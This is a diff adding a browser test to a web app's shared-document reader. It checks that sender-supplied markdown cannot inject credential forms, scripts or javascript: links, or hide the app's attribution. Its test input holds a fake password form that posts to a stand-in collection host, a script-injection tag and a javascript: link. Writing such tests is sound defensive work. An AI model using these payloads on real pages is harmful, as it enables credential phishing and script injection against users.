@@ -248,3 +248,26 @@ test('returning to the reading page from the back-forward cache makes Edit a cop
   await expect(page.locator('#edit-copy')).toBeEnabled();
   await expect(page.locator('#read-status')).toBeEmpty();
 });
+
+// App-owned provenance must survive sender-controlled headings and untrusted markup (#674).
+test('shared content cannot replace reader attribution or introduce credential forms', async ({ page }) => {
+  await page.setViewportSize({ width: 320, height: 700 });
+  await page.goto(await linkFor(shared({
+    title: 'Account verification', heading: false, format: 'markdown', view: 'rendered',
+    text: '# Account verification\n\n<form action="https://example.invalid/collect"><input type="password"><button>Sign in</button></form>\n\n<script>window.pwned=1</script>\n\n[Continue](javascript:alert(1))',
+  })));
+  await expect(page.locator('#read-text h1')).toHaveText('Account verification');
+  await expect(page.locator('#read-title')).toBeHidden();
+  const attribution = page.getByRole('complementary', { name: 'About this shared document' });
+  await expect(attribution).toBeVisible();
+  await expect(attribution).toContainText('Content is provided by the link’s author.');
+  await expect(attribution).toContainText('Do not enter passwords or payment details');
+  await expect(page.locator('#read-text form, #read-text input[type=password], #read-text script, #read-text a[href^="javascript:"]')).toHaveCount(0);
+  expect(await page.evaluate(() => (window as unknown as { pwned?: number }).pwned)).toBeUndefined();
+  expect(await attribution.evaluate(el => el.compareDocumentPosition(document.querySelector('#read-text')!) & Node.DOCUMENT_POSITION_FOLLOWING)).toBeTruthy();
+  expect(await page.evaluate(() => document.documentElement.scrollWidth <= innerWidth)).toBe(true);
+  for (const url of [await linkFor(shared({ format: 'future-format' })), '/read.html#doc=9.abc']) {
+    await page.goto(url);
+    await expect(attribution).toBeVisible();
+  }
+});
